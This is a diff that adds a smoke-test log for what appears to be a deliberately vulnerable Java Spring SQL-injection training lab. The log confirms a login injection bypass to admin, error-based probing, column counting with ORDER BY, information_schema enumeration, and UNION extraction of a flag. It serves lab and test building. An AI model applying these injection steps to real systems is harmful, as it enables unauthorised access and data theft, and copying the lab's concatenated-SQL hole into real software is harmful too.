@@ -1,0 +1,22 @@
+=== sqli-java-spring smoke test | base=http://127.0.0.1:8080 ===
+[PASS] healthz returns 200 UP/UP | HTTP 200 {"status":"UP","db":"UP"}
+[PASS] unauthenticated /api/assets is 401 | HTTP 401 {"error":"未登录或会话已过期"}
+[PASS] wrong password form login is rejected | HTTP 302 Location=/?error=1
+[PASS] login SQLi bypass lands on /dashboard as admin | HTTP 200 final_url=http://127.0.0.1:8080/dashboard cookies=['JSESSIONID']
+[PASS] dashboard hides admin hints and SQL debug output | no admin notice / table name / SQL echo / raw JSON hint in page
+[PASS] session belongs to admin without password | HTTP 200 {"id":1,"username":"admin","displayName":"系统管理员","role":"ADMIN"}
+[PASS] normal asset query ?id=1 works and SQL is concatenated | HTTP 200 asset=核心业务网关 query=SELECT id, asset_name, category, owner FROM assets WHERE id = 1
+[PASS] error-based probe id=1' leaks SQL syntax error | HTTP 500 detail=You have an error in your SQL syntax; check the manual that corresponds to your MySQL serv...
+[PASS] ORDER BY 4 succeeds (4 columns) | HTTP 200
+[PASS] ORDER BY 5 fails -> confirms 4 columns | HTTP 500 detail=Unknown column '5' in 'order clause'
+[PASS] information_schema enumerates tables | HTTP 200 tables=assets,secret_flags,users
+[PASS] information_schema enumerates secret_flags columns | HTTP 200 columns=flag,id
+[PASS] UNION injection extracts flag from secret_flags | HTTP 200 flag=flag{dev_sqli_java_spring_2026}
+[PASS] extracted flag equals injected expected flag | expected=flag{dev_sqli_java_spring_2026} extracted=flag{dev_sqli_java_spring_2026}
+[PASS] /verify rejects wrong flag | HTTP 200 {"passed":false}
+[PASS] /verify treats missing flag as not passed | HTTP 200 {"passed":false}
+[PASS] /verify accepts extracted flag | HTTP 200 {"passed":true}
+[PASS] normal analyst login still works | HTTP 200 {"success":true,"user":{"id":2,"username":"analyst","displayName":"资产分析员","role":"ANALYST"}}
+[PASS] logout invalidates session | HTTP 200 final_url=http://127.0.0.1:8080/?error=loggedout
+[PASS] session no longer valid after logout | HTTP 401 {"error":"未登录或会话已过期"}
+=== RESULT: 20/20 checks passed, 0 failed ===
